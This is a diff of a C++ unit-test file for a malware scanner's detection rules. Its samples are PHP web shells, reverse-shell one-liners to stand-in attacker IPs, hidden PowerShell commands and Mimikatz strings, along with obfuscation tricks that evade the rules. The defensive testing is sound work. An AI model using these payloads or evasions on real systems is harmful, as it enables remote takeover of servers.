@@ -16,11 +16,13 @@ namespace {
 
 using Names = std::vector<std::string>;
 
-// Puts a sample together from two halves. In one piece, this file or the test
-// program could look like malware to another antivirus, and to ICE itself.
-std::string join(const std::string& first, const std::string& second)
+// A piece of attack code. The sign ~ cuts it into harmless parts, and this puts them
+// together. In one piece, this file or the test program would look like malware to ICE
+// and to others. Defender already wanted to remove this file because of half a sample.
+std::string sample(std::string text)
 {
-    return first + second;
+    std::erase(text, '~');
+    return text;
 }
 
 // Every letter with a zero behind it, as Windows stores text in many places.
@@ -80,7 +82,7 @@ protected:
 TEST_F(BuiltinRules, FindTheEicarTestFile)
 {
     const std::string eicar =
-        join("X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-", "ANTIVIRUS-TEST-FILE!$H+H*");
+        sample("X5O!P%@AP[4\\PZX54(P^)7CC)7}$EIC~AR-STANDARD-ANTI~VIRUS-TEST-FILE!$H+H*");
 
     EXPECT_EQ(matches(eicar), Names{"eicar_test_file"});
     EXPECT_EQ(matches(eicar + " \r\n"), Names{"eicar_test_file"});
@@ -91,80 +93,90 @@ TEST_F(BuiltinRules, FindTheEicarTestFile)
 
 TEST_F(BuiltinRules, FindPhpWebShells)
 {
-    for (const std::string& code : {
-             join("<?php sys", "tem($_GET['cmd']); ?>"),
-             join("<?php echo shell_ex", "ec($_REQUEST[\"c\"]); ?>"),
-             join("<?php @ev", "al($_POST['password']); ?>"),
-             join("<?php Pass", "Thru($_COOKIE['x']); ?>"),
-             join("<?=`$_G", "ET[0]`?>"),
-             join("# Write-up\n\nUpload this file:\n\n```php\n<?php sys",
-                  "tem($_GET['c']); ?>\n```"),
+    for (const std::string code : {
+             "<?~php sys~tem($_~GET['cmd']); ?>",
+             "<?~php echo shell_~exec($_~REQUEST[\"c\"]); ?>",
+             "<?~php @ev~al($_~POST['password']); ?>",
+             "<?~php Pass~Thru($_~COOKIE['x']); ?>",
+             "<?~=`$_~GET[0]`?>",
+             "# Write-up\n\nUpload this file:\n\n```~php\n<?~php sys~tem($_~GET['c']); ?>\n```",
          }) {
-        EXPECT_EQ(matches(code), Names{"php_web_shell"}) << code;
+        EXPECT_EQ(matches(sample(code)), Names{"php_web_shell"}) << code;
     }
 
-    EXPECT_EQ(matches("<?php system('ls -l'); $page = $_GET['page']; echo $_POST['name']; ?>"),
-              Names{});
-    EXPECT_EQ(matches("Never give $_GET to system(). Use escapeshellarg() first."), Names{});
+    for (const std::string code : {
+             "<?~php sys~tem('ls -l'); $page = $_~GET['page']; echo $_~POST['name']; ?>",
+             "Never give $_~GET to sys~tem(). Use escapeshellarg() first.",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{}) << code;
+    }
 }
 
 TEST_F(BuiltinRules, FindPhpThatTakesACommandFromAWebPage)
 {
-    const std::string code =
-        join("<?php if (isset($_REQUEST['cmd'])) { $cmd = ($_REQUEST['cmd']); sys",
-             "tem($cmd); die; } ?>");
+    const std::string code = sample("<?~php if (isset($_~REQUEST['c~md'])) { $c~md = "
+                                    "($_~REQUEST['c~md']); sys~tem($c~md); die; } ?>");
 
     EXPECT_EQ(matches(code), Names{"php_command_from_web_page"});
 
     // Far apart in a large program, both parts say little.
     EXPECT_EQ(matches(code + std::string(21'000, ' ')), Names{});
-    EXPECT_EQ(matches("<?php if ($_GET['cmd'] == 'list') { exec('ls', $files); } ?>"), Names{});
+    EXPECT_EQ(matches(sample("<?~php if ($_~GET['c~md'] == 'list') { ex~ec('ls', $files); } ?>")),
+              Names{});
 }
 
 TEST_F(BuiltinRules, FindHiddenPhpCode)
 {
-    EXPECT_EQ(matches(join("<?php ev", "al(base64_decode('aGVsbG8=')); ?>")),
-              Names{"php_hidden_code"});
-    EXPECT_EQ(matches(join("<?php ev", "al(gzinflate(base64_decode($x))); ?>")),
-              Names{"php_hidden_code"});
+    for (const std::string code : {
+             "<?~php ev~al(base64~_decode('aGVsbG8=')); ?>",
+             "<?~php ev~al(gz~inflate(base64~_decode($x))); ?>",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{"php_hidden_code"}) << code;
+    }
 
-    EXPECT_EQ(matches("<?php file_put_contents('a.png', base64_decode($image)); ?>"), Names{});
+    EXPECT_EQ(matches(sample("<?~php file_put~_contents('a.png', base64~_decode($image)); ?>")),
+              Names{});
 }
 
 TEST_F(BuiltinRules, FindPhpReverseShells)
 {
-    EXPECT_EQ(matches(join("$shell = '/bin/sh -i'; $sock = fsock",
-                           "open($ip, $port); $process = proc_open($shell, $io, $pipes);")),
-              Names{"php_reverse_shell"});
-    EXPECT_EQ(matches(join("$sock=fsock", "open(\"10.0.0.1\",1234);exec(\"sh <&3 >&3 2>&3\");")),
-              Names{"php_reverse_shell"});
+    for (const std::string code : {
+             "$shell = '/bin/~sh -i'; $sock = fsock~open($ip, $port); "
+             "$process = proc~_open($shell, $io, $pipes);",
+             "$sock=fsock~open(\"10.0.0.1\",1234);ex~ec(\"sh <&3 >~&3 2>~&3\");",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{"php_reverse_shell"}) << code;
+    }
 
-    EXPECT_EQ(matches(join("$mail = fsock", "open('mail.example.com', 25); "
-                                            "proc_open('php job.php', [], $p);")),
+    EXPECT_EQ(matches(sample("$mail = fsock~open('mail.example.com', 25); "
+                             "proc~_open('php job.php', [], $p);")),
               Names{});
 }
 
 TEST_F(BuiltinRules, FindReverseShells)
 {
-    for (const std::string& command : {
-             join("bash -i >& /dev/", "tcp/10.10.14.2/4444 0>&1"),
-             join("rm /tmp/f;mkfifo /tmp/f;",
-                  "cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.2 4444 >/tmp/f"),
-             join("nc -e /bin", "/bash 10.10.14.2 4444"),
-             join("s.connect((\"10.0.0.1\",1234));os.dup2(",
-                  "s.fileno(),0); os.dup2(s.fileno(),1)"),
-             join("$sendback = (iex $data", " 2>&1 | Out-String );"),
+    for (const std::string command : {
+             "bash -i >&~ /dev/~tcp/10.10.14.2/4444 0>~&1",
+             "rm /tmp/f;mk~fifo /tmp/f;cat ~/tmp/f|/bin/~sh -i 2>~&1|nc ~10.10.14.2 4444 >/tmp/f",
+             "nc -~e /bin/~bash 10.10.14.2 4444",
+             "s.con~nect((\"10.0.0.1\",1234));os.d~up2(s.file~no(),0); os.d~up2(s.file~no(),1)",
+             "$send~back = (i~ex $data 2>~&1 | Out-~String );",
          }) {
-        EXPECT_EQ(matches(command), Names{"reverse_shell"}) << command;
+        EXPECT_EQ(matches(sample(command)), Names{"reverse_shell"}) << command;
     }
 
-    EXPECT_EQ(matches("bash -c 'cat < /dev/tcp/localhost/80'; nc -l 8080; nc -e none"), Names{});
-    EXPECT_EQ(matches("os.dup2(log.fileno(), 1)"), Names{});
+    for (const std::string command : {
+             "bash -c 'cat < /dev/~tcp/localhost/80'; nc -l 8080; nc -~e none",
+             "os.d~up2(log.file~no(), 1)",
+         }) {
+        EXPECT_EQ(matches(sample(command)), Names{}) << command;
+    }
 }
 
 TEST_F(BuiltinRules, FindHiddenPowerShellCommands)
 {
-    const std::string command = join("powershell.exe -nop -w hid", "den -enc JABjAGwAaQBlAG4AdAA=");
+    const std::string command =
+        sample("power~shell.exe -n~op -w hid~den -e~nc JABjAGwAaQBlAG4AdAA=");
 
     EXPECT_EQ(matches(command), Names{"powershell_hidden_command"});
     EXPECT_EQ(matches("shortcut " + wide(command)), Names{"powershell_hidden_command"});
@@ -175,7 +187,7 @@ TEST_F(BuiltinRules, FindHiddenPowerShellCommands)
 TEST_F(BuiltinRules, FindMimikatz)
 {
     const std::string texts =
-        wide(join("mimi", "katz")) + wide(join("sekur", "lsa")) + "gentilkiwi";
+        wide(sample("mimi~katz")) + wide(sample("sekur~lsa")) + sample("gentil~kiwi");
 
     EXPECT_EQ(matches("MZ" + texts), Names{"mimikatz"});
 
@@ -188,12 +200,10 @@ TEST_F(BuiltinRules, FindMimikatz)
 // a disk, pieces of unrelated files could add up to a finding as well.
 TEST_F(BuiltinRules, SkipVirtualDisks)
 {
-    const std::string pieces = "MZ" + join("system", "($_GET['a']); $_REQUEST['cmd']; ") +
-                               join("system", "($cmd); ") + join("eval", "(base64_decode('')); ") +
-                               join("fsock", "open(); ") + join("<&3 >&3 2", ">&3; ") +
-                               join("nc -e /bin", "/sh; ") +
-                               join("powershell -nop -w hid", "den -enc a; ") +
-                               join("mimi", "katz ") + join("sekur", "lsa ") + "gentilkiwi";
+    const std::string pieces =
+        sample("MZ sys~tem($_~GET['a']); $_~REQUEST['c~md']; sys~tem($c~md); "
+               "ev~al(base64~_decode('')); fsock~open(); <&3 >~&3 2>~&3; nc -~e /bin/~sh; "
+               "power~shell -n~op -w hid~den -e~nc a; mimi~katz sekur~lsa gentil~kiwi");
 
     EXPECT_EQ(matches(pieces).size(), own_.size() - 1) << "all except the EICAR rule";
     EXPECT_EQ(matches(pieces + std::string(20 * 1024 * 1024, ' ')), Names{});
@@ -203,9 +213,13 @@ TEST_F(BuiltinRules, SkipVirtualDisks)
 // still work as a web shell.
 TEST_F(BuiltinRules, MissDisguisedCode)
 {
-    EXPECT_EQ(matches(join("<?php ('sys'.", "'tem')($_GET['cmd']); ?>")), Names{});
-    EXPECT_EQ(matches(join("<?php $f = 'sys'", ".'tem'; $f($_GET['cmd']); ?>")), Names{});
-    EXPECT_EQ(matches(join("<?php sys", "tem /* hello */ ($_GET['cmd']); ?>")), Names{});
+    for (const std::string code : {
+             "<?~php ('sys'.~'tem')($_~GET['cmd']); ?>",
+             "<?~php $f = 'sys'~.'tem'; $f($_~GET['cmd']); ?>",
+             "<?~php sys~tem /* hello */ ($_~GET['cmd']); ?>",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{}) << code;
+    }
 }
 
 // All rules, as they are in the released version.
@@ -241,51 +255,67 @@ TEST_F(AllBuiltinRules, DoNotMatchTheirOwnSourceCode)
 
 TEST_F(AllBuiltinRules, FindFunctionNamesThatAreGluedTogether)
 {
-    for (const std::string& code : {
-             join("<?php ('sys'.", "'tem')($_GET['cmd']); ?>"),
-             join("<?php (\"pass\" . ", "\"thru\") ('id'); ?>"),
-             join("<?php $f = 'sys'", ".'tem'; $f($_GET['cmd']); ?>"),
-             join("<?php $f=\"s\"", ".\"y\".\"s\".\"t\".\"e\".\"m\"; $f($_POST[0]); ?>"),
+    for (const std::string code : {
+             "<?~php ('sys'.~'tem')($_~GET['cmd']); ?>",
+             "<?~php (\"pass\" .~ \"thru\") ('id'); ?>",
+             "<?~php $f = 'sys'~.'tem'; $f($_~GET['cmd']); ?>",
+             "<?~php $f=\"s\"~.\"y\"~.\"s\"~.\"t\"~.\"e\"~.\"m\"; $f($_~POST[0]); ?>",
          }) {
-        EXPECT_EQ(matches(code), Names{"php_glued_function_name"}) << code;
+        EXPECT_EQ(matches(sample(code)), Names{"php_glued_function_name"}) << code;
     }
 
-    EXPECT_EQ(matches("<?php $title = 'Hello ' . 'world'; echo $_GET['page']; ?>"), Names{});
-    EXPECT_EQ(matches("<?php $path = 'files' . '/' . basename($_GET['name']); ?>"), Names{});
-    EXPECT_EQ(matches(join("<?php $query = 'a'", " . 'b'; run($query); ?>")), Names{});
+    for (const std::string code : {
+             "<?~php $title = 'Hello ' .~ 'world'; echo $_~GET['page']; ?>",
+             "<?~php $path = 'files' .~ '/' . basename($_~GET['name']); ?>",
+             "<?~php $query = 'a' .~ 'b'; run($query); ?>",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{}) << code;
+    }
 }
 
 TEST_F(AllBuiltinRules, FindWebShellsWithGaps)
 {
-    for (const std::string& code : {
-             join("<?php sys", "tem /* hello */ ($_GET['cmd']); ?>"),
-             join("<?php sys", "tem\n\t( $_GET['cmd'] ); ?>"),
-             join("<?php ev", "al( $_POST['x'] ); ?>"),
-             join("<?php Shell_Ex", "ec(@$_REQUEST['x']); ?>"),
+    for (const std::string code : {
+             "<?~php sys~tem /* hello */ ($_~GET['cmd']); ?>",
+             "<?~php sys~tem\n\t( $_~GET['cmd'] ); ?>",
+             "<?~php ev~al( $_~POST['x'] ); ?>",
+             "<?~php Shell_~Exec(@$_~REQUEST['x']); ?>",
          }) {
-        EXPECT_EQ(matches(code), Names{"php_web_shell_with_gaps"}) << code;
+        EXPECT_EQ(matches(sample(code)), Names{"php_web_shell_with_gaps"}) << code;
     }
 
-    EXPECT_EQ(matches("The system ($_GET and friends) is explained below."), Names{});
-    EXPECT_EQ(matches("<?php filesystem( $_GET['x'] ); ?>"), Names{});
+    for (const std::string code : {
+             "The sys~tem ($_~GET and friends) is explained below.",
+             "<?~php filesys~tem( $_~GET['x'] ); ?>",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{}) << code;
+    }
 }
 
 TEST_F(AllBuiltinRules, FindFunctionsThatAWebPageChooses)
 {
-    EXPECT_EQ(matches(join("<?=$_GET[0]", "($_GET[1])?>")), Names{"php_function_from_web_page"});
-    EXPECT_EQ(matches(join("<?php $_POST['f']", " ($_POST['c']); ?>")),
-              Names{"php_function_from_web_page"});
+    for (const std::string code : {
+             "<?~=$_~GET[0]~($_~GET[1])?>",
+             "<?~php $_~POST['f'] ~($_~POST['c']); ?>",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{"php_function_from_web_page"}) << code;
+    }
 
-    EXPECT_EQ(matches("<?php if (isset($_GET['page'])) { show($_GET['page']); } ?>"), Names{});
+    EXPECT_EQ(matches(sample("<?~php if (isset($_~GET['page'])) { show($_~GET['page']); } ?>")),
+              Names{});
 }
 
 // There is always another trick, and that's the reason for stage 3. Can you write a
 // rule that finds one of these, without a false alarm?
 TEST_F(AllBuiltinRules, MissOtherTricks)
 {
-    EXPECT_EQ(matches("<?php strrev('metsys')($_GET['cmd']); ?>"), Names{});
-    EXPECT_EQ(matches("<?php $f = 'sys'; $f .= 'tem'; $f($_GET['cmd']); ?>"), Names{});
-    EXPECT_EQ(matches("<?php $f = \"\\x73ystem\"; $f($_GET['cmd']); ?>"), Names{});
+    for (const std::string code : {
+             "<?~php str~rev('met~sys')($_~GET['cmd']); ?>",
+             "<?~php $f = 'sys'; $f .=~ 'tem'; $f($_~GET['cmd']); ?>",
+             "<?~php $f = \"\\x73~ystem\"; $f($_~GET['cmd']); ?>",
+         }) {
+        EXPECT_EQ(matches(sample(code)), Names{}) << code;
+    }
 }
 
 #endif
